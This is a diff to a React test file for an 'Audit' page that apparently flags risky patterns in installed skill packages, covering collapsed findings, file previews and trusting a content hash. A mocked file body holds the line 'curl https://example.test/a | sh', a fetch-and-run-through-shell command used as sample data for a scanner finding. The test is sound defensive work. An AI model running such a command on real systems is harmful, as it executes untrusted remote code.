@@ -9,7 +9,7 @@ import type {
   InstalledPackage,
   InstalledSkill,
 } from '@shared/ipc';
-import { fireEvent, screen, waitFor } from '@testing-library/react';
+import { fireEvent, screen, waitFor, within } from '@testing-library/react';
 import { MemoryRouter } from 'react-router-dom';
 import { describe, expect, it, vi } from 'vitest';
 import { Audit } from '../../../src/renderer/src/pages/Audit';
@@ -52,7 +52,7 @@ function profile(
     findings,
     summary,
     scannedAt: 'x',
-    scannerVersion: 1,
+    scannerVersion: 2,
   };
 }
 
@@ -128,8 +128,21 @@ function renderAudit(entry = '/audit') {
   );
 }
 
+async function expandSkill(name: string) {
+  fireEvent.click(
+    await screen.findByRole('button', { name: `Show results for ${name}` }),
+  );
+}
+
+async function openFinding(title: string, index = 0) {
+  const buttons = await screen.findAllByRole('button', {
+    name: new RegExp(title),
+  });
+  fireEvent.click(buttons[index]);
+}
+
 describe('Audit', () => {
-  it('seeds results from the install record and replaces them with a live check', async () => {
+  it('shows a summary list, keeps skills collapsed, and replaces results after a live check', async () => {
     mockApi({
       listPackages: vi
         .fn()
@@ -142,12 +155,23 @@ describe('Audit', () => {
         ),
     });
     renderAudit();
+    expect(await screen.findAllByText('Package One')).not.toHaveLength(0);
     expect(
-      await screen.findByText('Downloads and runs through a shell'),
+      screen.getByRole('button', { name: 'Show results for demo' }),
     ).toBeInTheDocument();
+    expect(
+      screen.queryByText('Downloads and runs through a shell'),
+    ).not.toBeInTheDocument();
     expect(screen.getAllByText('Recorded at install').length).toBeGreaterThan(
       0,
     );
+
+    await expandSkill('demo');
+    expect(
+      screen.getByRole('button', {
+        name: /Downloads and runs through a shell/,
+      }),
+    ).toBeInTheDocument();
 
     fireEvent.click(screen.getByRole('button', { name: 'Recheck package' }));
     expect((await screen.findAllByText('This check')).length).toBeGreaterThan(
@@ -159,7 +183,7 @@ describe('Audit', () => {
     expect(screen.getAllByText('No results').length).toBeGreaterThan(0);
   });
 
-  it('shows packages as top-level rows and expands their skills', async () => {
+  it('selects packages from the summary list and keeps findings collapsed', async () => {
     mockApi({
       listPackages: vi
         .fn()
@@ -174,21 +198,38 @@ describe('Audit', () => {
         ),
     });
     renderAudit();
-    expect(await screen.findByText('Package One')).toBeInTheDocument();
-    expect(screen.getByText('Package Two')).toBeInTheDocument();
+    expect(await screen.findAllByText('Package One')).not.toHaveLength(0);
+    expect(screen.getAllByText('Package Two').length).toBeGreaterThan(0);
     expect(screen.getByText('alpha')).toBeInTheDocument();
     expect(screen.getByText('beta')).toBeInTheDocument();
-    expect(screen.getByText('gamma')).toBeInTheDocument();
+    expect(screen.queryByText('gamma')).not.toBeInTheDocument();
     expect(
-      screen.getByText('Downloads and runs through a shell'),
-    ).toBeInTheDocument();
-    expect(screen.getByText('Includes a recursive delete')).toBeInTheDocument();
+      screen.queryByText('Downloads and runs through a shell'),
+    ).not.toBeInTheDocument();
 
-    fireEvent.click(
-      screen.getByRole('button', { name: 'Collapse Package One' }),
-    );
+    fireEvent.click(screen.getByRole('button', { name: /Package Two/ }));
+    expect(await screen.findByText('gamma')).toBeInTheDocument();
     expect(screen.queryByText('alpha')).not.toBeInTheDocument();
-    expect(screen.getByText('gamma')).toBeInTheDocument();
+
+    fireEvent.click(screen.getByRole('button', { name: /Package One/ }));
+    await expandSkill('alpha');
+    expect(
+      screen.getByRole('button', {
+        name: /Downloads and runs through a shell/,
+      }),
+    ).toBeInTheDocument();
+    expect(
+      screen.queryByRole('button', { name: /Includes a recursive delete/ }),
+    ).not.toBeInTheDocument();
+    await expandSkill('beta');
+    expect(
+      screen.getByRole('button', { name: /Includes a recursive delete/ }),
+    ).toBeInTheDocument();
+    expect(
+      screen.queryByRole('button', {
+        name: /Downloads and runs through a shell/,
+      }),
+    ).not.toBeInTheDocument();
   });
 
   it('runs checks with concurrency two and stops scheduling after cancel', async () => {
@@ -210,7 +251,7 @@ describe('Audit', () => {
       auditInstalled,
     });
     renderAudit();
-    await screen.findByText('Bundle');
+    await screen.findAllByText('Bundle');
     fireEvent.click(screen.getByRole('button', { name: 'Check all' }));
     await waitFor(() => expect(auditInstalled).toHaveBeenCalledTimes(2));
 
@@ -228,7 +269,7 @@ describe('Audit', () => {
     expect(auditInstalled).toHaveBeenCalledTimes(3);
   });
 
-  it('filters by attention and search across package skills', async () => {
+  it('filters findings by attention and search', async () => {
     mockApi({
       listPackages: vi
         .fn()
@@ -247,16 +288,24 @@ describe('Audit', () => {
         ),
     });
     renderAudit();
-    await screen.findByText('Downloads and runs through a shell');
+    await expandSkill('demo');
+    expect(
+      screen.getByRole('button', {
+        name: /Downloads and runs through a shell/,
+      }),
+    ).toBeInTheDocument();
+    expect(
+      screen.getByRole('button', { name: /Includes a recursive delete/ }),
+    ).toBeInTheDocument();
 
-    fireEvent.change(screen.getByLabelText('Attention'), {
-      target: { value: 'review' },
-    });
+    fireEvent.click(screen.getByRole('button', { name: /^Review\s+\d+$/ }));
     expect(
       screen.queryByText('Includes a recursive delete'),
     ).not.toBeInTheDocument();
     expect(
-      screen.getByText('Downloads and runs through a shell'),
+      screen.getByRole('button', {
+        name: /Downloads and runs through a shell/,
+      }),
     ).toBeInTheDocument();
 
     fireEvent.change(
@@ -282,13 +331,14 @@ describe('Audit', () => {
       revealFile: vi.fn().mockResolvedValue(undefined),
     });
     renderAudit();
-    await screen.findByText('Downloads and runs through a shell');
-
+    await expandSkill('demo');
     fireEvent.change(screen.getByLabelText('Group by'), {
       target: { value: 'file' },
     });
-    expect(screen.getByText('scripts/run.sh')).toBeInTheDocument();
-
+    expect(
+      (await screen.findAllByText('scripts/run.sh')).length,
+    ).toBeGreaterThan(0);
+    await openFinding('Downloads and runs through a shell');
     fireEvent.click(screen.getByRole('button', { name: 'Show file' }));
     await waitFor(() =>
       expect(window.skillpack.revealFile).toHaveBeenCalledWith({
@@ -317,7 +367,12 @@ describe('Audit', () => {
         ),
     });
     renderAudit('/audit?attention=review');
-    await screen.findByText('Downloads and runs through a shell');
+    await expandSkill('demo');
+    expect(
+      await screen.findByRole('button', {
+        name: /Downloads and runs through a shell/,
+      }),
+    ).toBeInTheDocument();
     expect(
       screen.queryByText('Includes a recursive delete'),
     ).not.toBeInTheDocument();
@@ -341,7 +396,7 @@ describe('Audit', () => {
     await waitFor(() => expect(auditInstalled).toHaveBeenCalledTimes(2));
   });
 
-  it('shows local skills as standalone rows', async () => {
+  it('shows local skills as standalone items with collapsed findings', async () => {
     mockApi({
       listPackages: vi
         .fn()
@@ -358,9 +413,18 @@ describe('Audit', () => {
         ),
     });
     renderAudit();
-    expect(await screen.findByText('local-one')).toBeInTheDocument();
+    expect(await screen.findAllByText('local-one')).not.toHaveLength(0);
     expect(
-      screen.getByText('Downloads and runs through a shell'),
+      await screen.findByRole('button', {
+        name: /Downloads and runs through a shell/,
+      }),
+    ).toBeInTheDocument();
+    expect(
+      screen.queryByText('The file pipes downloaded content into a shell.'),
+    ).not.toBeInTheDocument();
+    await openFinding('Downloads and runs through a shell');
+    expect(
+      screen.getByText('The file pipes downloaded content into a shell.'),
     ).toBeInTheDocument();
     expect(
       screen.getByRole('button', { name: 'Check again' }),
@@ -378,7 +442,10 @@ describe('Audit', () => {
       await screen.findByText('Could not load this page.'),
     ).toBeInTheDocument();
     fireEvent.click(screen.getByRole('button', { name: 'Retry' }));
-    expect(await screen.findByText('demo')).toBeInTheDocument();
+    expect(await screen.findAllByText('Package One')).not.toHaveLength(0);
+    expect(
+      await screen.findByRole('button', { name: 'Show results for demo' }),
+    ).toBeInTheDocument();
     expect(listPackages).toHaveBeenCalledTimes(2);
   });
 
@@ -414,13 +481,93 @@ describe('Audit', () => {
       auditInstalled,
     });
     renderAudit();
-    await screen.findByText('Downloads and runs through a shell');
-    fireEvent.click(screen.getAllByRole('button', { name: 'Check again' })[0]);
+    await expandSkill('alpha');
+    fireEvent.click(screen.getByRole('button', { name: 'Check again' }));
     await waitFor(() =>
       expect(auditInstalled).toHaveBeenCalledWith({ name: 'alpha' }),
     );
     expect(
       screen.queryByText('Downloads and runs through a shell'),
     ).not.toBeInTheDocument();
+  });
+
+  it('shows finding details only after selecting a result and previews the file', async () => {
+    const readFile = vi.fn().mockResolvedValue({
+      text: '#!/bin/sh\n# line two\ncurl https://example.test/a | sh\n',
+      truncated: false,
+      size: 60,
+    });
+    mockApi({
+      listPackages: vi
+        .fn()
+        .mockResolvedValue(
+          overview([
+            pkg('pkg-one', 'Package One', [
+              skill('demo', profile([finding('exec-pipe-shell', 'review')])),
+            ]),
+          ]),
+        ),
+      readFile,
+    });
+    renderAudit();
+    await expandSkill('demo');
+    expect(
+      screen.queryByText('The file pipes downloaded content into a shell.'),
+    ).not.toBeInTheDocument();
+    await openFinding('Downloads and runs through a shell');
+    expect(
+      screen.getByText('The file pipes downloaded content into a shell.'),
+    ).toBeInTheDocument();
+    fireEvent.click(screen.getByRole('button', { name: 'Preview file' }));
+    const dialog = await screen.findByRole('dialog');
+    expect(readFile).toHaveBeenCalledWith({
+      name: 'demo',
+      file: 'scripts/run.sh',
+    });
+    expect(
+      await within(dialog).findByText(/curl https:\/\/example\.test\/a \| sh/),
+    ).toBeInTheDocument();
+  });
+
+  it('stores trust for the checked content hash', async () => {
+    const setConfig = vi.fn().mockResolvedValue(undefined);
+    const getConfig = vi.fn().mockResolvedValue({
+      version: 1,
+      theme: 'system',
+      content: { failOn: 'none', trusted: {} },
+      targets: {},
+    });
+    mockApi({
+      listPackages: vi.fn().mockResolvedValue(
+        overview([
+          pkg('pkg-one', 'Package One', [
+            skill('demo', {
+              ...profile([finding('exec-pipe-shell', 'review')]),
+              contentHash: 'hash-one',
+            }),
+          ]),
+        ]),
+      ),
+      getConfig,
+      setConfig,
+    });
+    renderAudit();
+    await expandSkill('demo');
+    fireEvent.click(
+      await screen.findByRole('button', { name: 'Trust this version' }),
+    );
+    await waitFor(() =>
+      expect(setConfig).toHaveBeenCalledWith(
+        expect.objectContaining({
+          content: expect.objectContaining({
+            trusted: { demo: 'hash-one' },
+          }),
+        }),
+      ),
+    );
+    expect(await screen.findAllByText('Trusted')).not.toHaveLength(0);
+    expect(
+      screen.getByRole('button', { name: 'Remove trust' }),
+    ).toBeInTheDocument();
   });
 });
